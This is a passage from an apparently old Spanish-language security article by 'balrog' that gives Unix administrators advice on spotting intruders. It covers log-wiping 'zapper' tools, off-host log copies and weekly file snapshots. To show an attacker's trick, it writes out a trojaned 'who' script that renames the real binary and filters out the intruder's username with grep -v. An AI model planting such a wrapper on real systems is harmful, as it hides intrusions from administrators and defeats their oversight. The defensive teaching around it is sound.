+       ficheros de arranque, buscando lineas que puedan comprometer el
+       sistema.
+
+
+  Despues de mirar todo eso y seguramente hayan mas tecnicas para ver que ha
+  podido pasar en el sistema, pasaremos a mirar si por un casual pillamos al
+  intruso con las manos en la masa, como puede ser mirar con un "who" o un
+  "w" para ver quienes estan conectados, si tienes la suerte de que esta
+  conectado y no te ha metido un who modificado para que no salga el usuario
+  que esta utilizando el, es cuando no se tiene que poner nervioso y
+  intentar monitorizar todos los pasos. Los atacantes tambien utilizan los
+  famosos "Zapper", que son ficheros que limpian huellas del usuario que
+  estan utilizando, estos ficheros se utilizan normalmente cuando ya se han
+  hecho root en el sistema, conque si ves en tu sistema algun fichero llamado
+  ZAP o algo por el estilo, puedes ir pensando bastante mal, es altamente
+  recomendable hacer copias de los logs en otros sitios, para que el zapper
+  borre los ficheros de logs por defecto pero siempre haya una copia de
+  seguridad en otra parte para tirar mano de ella. Anteriormente dije que era
+  necesario que los ficheros de logs, se guardaran alternativamente en otro
+  sitio que no sea /var/log, asi tendriamos varias pruebas, no solo las que
+  pueda modificar el, con zappers o a mano.  Por ejemplo, como poder crear
+  un who alternativo para engañar a un administrador en plan facil:
+
+  Mv /sbin/who /sbin/who2
+
+  Ahora editas un fichero que se llame "who" y pones en su interior los
+  siguiente:
+
+#!/bin/sh
+who2 | grep -v atacante
+
+  Pues ya tienes un script que se llama "who" en la ruta PATH que si el
+  administrador tira de el, no vera el usuario conectado, ya que el
+  "grep -v" no te saca la coincidencia que le pasas como parametro.
+
+  Hay que pensar que la mayoria de gente que realiza estas incursiones,
+  son personas jovenes con afan de superacion, (algunos unos
+  imbeciles...), que no pueden hacer lo que hacen con su sistema en su
+  casa, ya que no todos podemos tener un SUN o similar. Con esto digo
+  que   hay que tener paciencia y no fastidiar a una persona por un simple
+  escaneo que no significa nada de nada.  Esto no significa que este a
+  favor o en contra de las incursiones a un sistema, por si se puede mal
+  interpretar, cada uno haga lo que crea conveniente. Y repito que de una
+  incursion a un sistema se aprende mucho si sabes aprovecharla, te juegas
+  el puesto de trabajo o un buen puro del director general, pero si sabes
+  solucionar pronto los problemas, no deberias tener problemas, si estas
+  atento a todo lo que tienes en tu sistema y a los posibles fallos de
+  seguridad que esten a orden del dia, no deberia tener ningun problema.
+
+  Lo mas importante aun, es conocer tu sistema 100 %, te ayudaria mucho
+  hacer sucesivos volcados de todos los ficheros del sistema a un fichero
+  y guardarlo en un disco o soporte magnetico, y cada semana hacer lo mismo
+  y comparar las diferencias que haya en uno y otro, para ver si hay
+  ficheros que no sean de tu agrado. Tener apuntado los programas que
+  instalas en el sistema tambien son una buena idea. Concienciar al usuario,
+  una ardua tarea, pero tambien muy importante...
+
+  Para finalizar decir que cada uno se tiene que dedicar a lo que mas le
+  gusta y a lo que es... no todos podemos ser profesionales en todos los
+  campos, conque cada uno que se dedique a lo que sabe, administradores a
+  administrar, consultores de seguridad a la seguridad.
+
+
+  |balrog| - balrog@undersec.com
